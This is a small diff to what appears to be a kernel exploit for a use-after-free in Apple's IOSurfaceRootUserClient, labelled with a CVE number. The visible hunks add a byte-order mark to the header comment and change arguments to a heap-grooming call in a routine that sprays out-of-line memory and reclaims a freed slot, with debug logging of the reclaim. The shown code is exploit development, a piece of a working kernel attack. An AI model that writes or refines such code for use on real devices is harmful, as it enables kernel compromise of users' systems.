@@ -1,4 +1,4 @@
-// ---------------------------------------------------------------------------
+﻿// ---------------------------------------------------------------------------
 // CVE-2026-112477 - IOSurfaceRootUserClient registry UAF (kernel, selectors
 // 0x11 "register surface" / 0x12 "unregister surface").
 //
@@ -1640,7 +1640,7 @@ static void p2_unit(int u, int round) {
     // occupies, one of them covers it; the canary says which.
     int sprayed = oolSpray(64, (size_t)S, tag);
     int held = holdGroom(64, tag);
-    int surfed = (u == 3 || u == 1) ? surfGroom(32) : 0;
+    int surfed = (u == 3 || u == 1) ? surfGroom(32, 0, 0xA11CE) : 0;
     EV("[uaf][P2] unit=%d round=%d reclaim: ool=%d hold=%d surf=%d size=%d tag=%u",
        u, round, sprayed, held, surfed, S, tag);
     p2Save();
